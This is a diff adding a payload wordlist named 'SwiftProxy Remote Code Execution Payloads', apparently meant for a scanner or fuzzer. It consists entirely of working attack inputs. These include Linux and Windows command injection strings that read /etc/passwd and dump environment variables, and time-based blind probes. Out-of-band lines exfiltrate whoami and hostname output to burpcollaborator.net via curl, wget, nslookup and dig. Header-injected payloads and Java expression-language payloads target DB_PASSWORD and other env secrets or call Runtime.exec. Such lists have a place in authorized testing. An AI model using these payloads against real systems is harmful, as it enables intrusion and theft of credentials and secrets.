@@ -1,0 +1,233 @@
+# SwiftProxy Remote Code Execution Payloads
+# Covers: Command injection, blind RCE, time-based, PHP/ASP/Java code exec
+
+# ── Basic Command Injection (Linux) ──
+; id
+; ls
+; whoami
+; pwd
+; cat /etc/passwd
+; uname -a
+; ifconfig
+; id
+| id
+| whoami
+| ls
+| cat /etc/passwd
+|| id
+|| whoami
+|| ls
+& id
+& whoami
+&& id
+&& whoami
+&& ls -la
+`id`
+`whoami`
+`ls -la`
+$(id)
+$(whoami)
+$(ls -la)
+$(cat /etc/passwd)
+;id
+;whoami
+`id`
+`whoami`
+$(id)
+$(whoami)
+
+# ── Basic Command Injection (Windows) ──
+| dir
+| whoami
+| ipconfig
+| systeminfo
+| ver
+| tasklist
+| net user
+| netstat -an
+& dir
+& whoami
+&& dir
+&& whoami
+&& ipconfig
+; dir
+; whoami
+`dir`
+`whoami`
+$(dir)
+$(whoami)
+| powershell Get-Process
+| powershell Get-Service
+| cmd /c "whoami"
+| cmd.exe /c "dir"
+
+# ── Blind Command Injection (Time-based) ──
+; sleep 5
+; sleep 10
+| sleep 5
+| sleep 10
+& sleep 5
+& sleep 10
+&& sleep 5
+&& sleep 10
+`sleep 5`
+`sleep 10`
+$(sleep 5)
+$(sleep 10)
+; timeout 5
+| timeout 5
+& timeout 5
+&& timeout 5
+$(timeout 5)
+`timeout 5`
+$(ping -c 5 127.0.0.1)
+; ping -c 10 127.0.0.1
+| ping -c 10 127.0.0.1
+; python -c "import time; time.sleep(5)"
+| python -c "import time; time.sleep(10)"
+; bash -c "sleep 5"
+| bash -c "sleep 10"
+
+# ── Blind Command Injection (Windows) ──
+; ping -n 5 127.0.0.1
+| ping -n 10 127.0.0.1
+& ping -n 5 127.0.0.1
+&& ping -n 5 127.0.0.1
+$(ping -n 5 127.0.0.1)
+`ping -n 5 127.0.0.1`
+; timeout /t 5 /nobreak
+| timeout /t 5 /nobreak
+; powershell Start-Sleep -Seconds 5
+| powershell Start-Sleep -Seconds 10
+; powershell -Command "Start-Sleep 5"
+& powershell -Command "Start-Sleep 5"
+
+# ── Blind Command Injection (Out-of-Band/DNS) ──
+; nslookup $(whoami).burpcollaborator.net
+| nslookup $(whoami).burpcollaborator.net
+; nslookup `whoami`.burpcollaborator.net
+| nslookup `whoami`.burpcollaborator.net
+& nslookup $(whoami).burpcollaborator.net
+; curl http://burpcollaborator.net/$(whoami)
+| curl http://burpcollaborator.net/$(whoami)
+; wget http://burpcollaborator.net/$(whoami)
+; curl http://burpcollaborator.net/`whoami`
+; nslookup $(hostname).burpcollaborator.net
+| nslookup $(hostname).burpcollaborator.net
+; nslookup $(id).burpcollaborator.net
+; ping -c 1 $(whoami).burpcollaborator.net
+| ping -c 1 $(whoami).burpcollaborator.net
+; dig $(whoami).burpcollaborator.net
+| dig $(whoami).burpcollaborator.net
+
+# ── Advanced Shell Injection ──
+; echo $(whoami)
+; echo `whoami`
+| echo $(whoami)
+| echo `whoami`
+; echo $HOME
+; echo $USER
+; echo $PATH
+; env
+; printenv
+; set
+; export
+; alias
+; umask
+; id; ls; whoami
+; id && ls && whoami
+; id || ls || whoami
+; (id; ls; whoami)
+| (id; ls; whoami)
+; {id;ls;whoami;}
+; bash -c 'id; ls; whoami'
+| bash -c 'id; ls; whoami'
+; sh -c 'id; ls; whoami'
+; python3 -c "import os; os.system('id')"
+; python3 -c "import os; print(os.popen('id').read())"
+; python3 -c "import subprocess; print(subprocess.check_output(['id']))"
+; php -r "system('id');"
+; php -r "echo shell_exec('id');"
+; php -r "system('ls -la');"
+; perl -e "system('id')"
+; perl -e "print \`id\`"
+; ruby -e "system('id')"
+; ruby -e "puts \`id\`"
+; node -e "require('child_process').execSync('id', {stdio:[0,1,2]})"
+; node -e "const {execSync}=require('child_process');console.log(execSync('id').toString())"
+
+# ── URL/Form-Encoded Command Injection ──
+%3Bid
+%3Bls
+%3Bwhoami
+%7Cid
+%7Cls
+%7Cwhoami
+%26%26id
+%26%26ls
+%60id%60
+%60whoami%60
+$(id)
+$(ls)
+$(whoami)
+%24(id)
+%24(ls)
+%24(whoami)
+%250Aid
+%250Als
+%250Awhoami
+%0aid
+%0als
+%0awhoami
+
+# ── HTTP Header Injection (via RCE) ──
+User-Agent: $(id)
+User-Agent: $(whoami)
+User-Agent: `id`
+User-Agent: ;id;
+User-Agent: |id|
+Cookie: $(id)
+Cookie: ;id;
+Referer: $(whoami)
+X-Forwarded-For: $(id)
+X-Forwarded-For: ;id;
+X-Forwarded-Host: $(whoami)
+X-Real-IP: $(id)
+Accept-Language: $(id)
+
+# ── Java/Spring RCE ──
+${7*7}
+${user.name}
+${user.language}
+${user.country}
+${user.dir}
+${java.version}
+${java.os}
+${java.class.path}
+${java.home}
+${java.vm.version}
+${spring.username}
+${spring.password}
+${env.SECRET}
+${env.DB_PASSWORD}
+${env.HOME}
+${env.PATH}
+; ${7*7}
+| ${7*7}
+& ${7*7}
+$(exec id)
+$exp:${cmd('id')}
+$exp:${cmd('ls -la')}
+
+# ── Expression Language Injection ──
+${7*7}
+${{7*7}}
+#{7*7}
+*{7*7}
+{7*7}
+<%= 7*7 %>
+<%= Runtime.getRuntime().exec("id") %>
+<%= request.getParameter("cmd") %>
+<%= System.getProperty("user.name") %>
+<%= System.getProperty("user.dir") %>
+${"".getClass().forName("java.lang.Runtime").getMethod("exec","".getClass()).invoke("".getClass().forName("java.lang.Runtime").getMethod("getRuntime").invoke(null),"id")}
